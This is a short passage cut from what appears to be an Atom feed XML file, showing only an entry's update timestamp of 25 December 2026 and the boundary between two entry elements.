         <updated>2026-12-25T22:00:20.000Z</updated>
     </entry>
     <entry>
